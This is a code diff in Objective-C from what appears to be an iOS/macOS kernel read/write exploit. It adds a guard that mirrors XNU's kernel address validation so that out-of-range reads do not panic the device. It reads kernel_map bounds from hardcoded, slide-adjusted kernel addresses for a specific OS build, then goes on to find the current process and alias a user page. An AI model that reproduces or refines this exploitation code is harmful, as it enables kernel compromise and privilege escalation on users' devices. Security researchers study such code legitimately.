@@ -478,6 +478,8 @@ static BOOL socket_install_and_verify(KRWContext* context, KRWSocketSetup* setup
     BOOL readSessionOpen = NO;
     __block NSString* failure = nil;
     __block NSUInteger reads = 0;
+    __block uint64_t guardMapLo = 0;
+    __block uint64_t guardMapHi = 0;
 
     KRWSocketFail fail = ^BOOL(NSString* message) {
       if (!failure) failure = [message copy];
@@ -486,6 +488,16 @@ static BOOL socket_install_and_verify(KRWContext* context, KRWSocketSetup* setup
     };
     KRWSocketReadWord readWord = ^BOOL(uint64_t address, uint64_t* value, NSString* label) {
       if (reads >= 256) return fail(@"socket carrier setup reached its 256-read limit");
+      // Exact mirror of XNU copy_validate_kernel_addr(kaddr, 8): refuse out-of-range
+      // VAs cleanly before bulk host_statistics copyout can panic in copyio.c:410.
+      uint64_t kaddrC = (address & (1ULL << 55)) ? (address | 0xffffff8000000000ULL) : (address & 0x7ffffffffffULL);
+      uint64_t endAddr = address + 8;
+      uint64_t endC = (endAddr & (1ULL << 55)) ? (endAddr | 0xffffff8000000000ULL) : (endAddr & 0x7ffffffffffULL);
+      BOOL zoneOk = (kaddrC >= 0xffffffdc00000000ULL && endC < 0xfffffffc00000000ULL);
+      BOOL mapOk = (guardMapLo != 0 || guardMapHi != 0) && (kaddrC >= guardMapLo && endC <= guardMapHi);
+      if (!zoneOk && !mapOk) {
+          return fail([NSString stringWithFormat:@"setup read blocked by kernel_map guard addr=%@", krw_hex(address)]);
+      }
       if (![self readAtAddress:address output:value size:sizeof(*value)]) {
           return fail([NSString stringWithFormat:@"%@ read failed: %@", label, self.errorMessage]);
       }
@@ -512,6 +524,14 @@ static BOOL socket_install_and_verify(KRWContext* context, KRWSocketSetup* setup
             }
 
             [self emit:@"KRW inspecting socket carrier state"];
+            // Load kernel_map bounds globals used by copy_validate_kernel_addr (24B156 disasm 0xfffffff00a35a278-0x2a0).
+            uint64_t loVal = 0, hiVal = 0;
+            if ([self bulkReadAtAddress:0xfffffff007be58c0ULL + self.slide output:&loVal size:sizeof(loVal)] &&
+                [self bulkReadAtAddress:0xfffffff007be4e10ULL + self.slide output:&hiVal size:sizeof(hiVal)]) {
+                guardMapLo = loVal;
+                guardMapHi = hiVal;
+                [self emit:[NSString stringWithFormat:@"KRW kernel_map bounds lo=%@ hi=%@", krw_hex(guardMapLo), krw_hex(guardMapHi)]];
+            }
             if (!socket_open_resources(&setup, fail)) break;
             if (!socket_find_self_process(&_layout, self.slide, setup.vaBits, readWord, &setup.selfProc, fail)) break;
             if (!socket_map_user_page(&_layout, self.slide, &setup, readWord, readPointer, &setup.pageAlias, fail)) break;
